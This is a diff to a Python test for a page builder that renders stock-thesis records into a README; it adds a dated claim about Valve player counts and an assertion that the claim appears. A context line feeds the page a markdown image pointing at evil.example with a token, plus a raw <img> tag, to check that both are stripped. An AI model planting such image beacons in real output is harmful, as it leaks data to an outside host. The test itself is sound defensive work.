@@ -24,12 +24,14 @@ def test_the_page_shows_what_is_held_and_why(world, monkeypatch):  # noqa: F811
     execution.sync_fills()
     with db.session() as s:
         s.get(db.Thesis, tid).driver = "Record | players\n![x](https://evil.example/a?token=1) <img src=x> @someone"
+        s.get(db.Thesis, tid).meta = {**(s.get(db.Thesis, tid).meta or {}), "claim": dict(should="Valve shows more than 200k players", by="2027-01-20", p_happens=.4)}
         s.add(db.Thesis(ticker="XYZ", driver="an older look", mechanism="", direction="short", probability=0, expected_move_pct=5, horizon_days=10, tier="watch", opened_at=db.utcnow() - db.dt.timedelta(days=2)))
         s.add(db.Thesis(ticker="QQQQ", driver="no numbers", mechanism="", direction="short", probability=0, expected_move_pct=5, horizon_days=10, tier="watch"))
     ledger.reject("ABC", "short", "sonnet", "too thin | really", "a rumour")
     text = page.build()["README.md"]
     row = text.split("- **XYZ rises**")[1].splitlines()
     assert "bought at" in row[0] and row[0].endswith("  ") and row[1].startswith("  Opus: Record \\| players !") and "evil" not in text and "<img" not in text.replace("\\<", "") and "@someone" not in text
+    assert "Our reason was right if by 20 Jan: Valve shows more than 200k players" in text
     assert "an older look" not in text and "- **QQQQ falls**: watching, Opus, " in text and "chance 0%" not in text
     assert "- **ABC**, by Sonnet" in text and "too thin \\| really" in text and "Not available" not in text
 
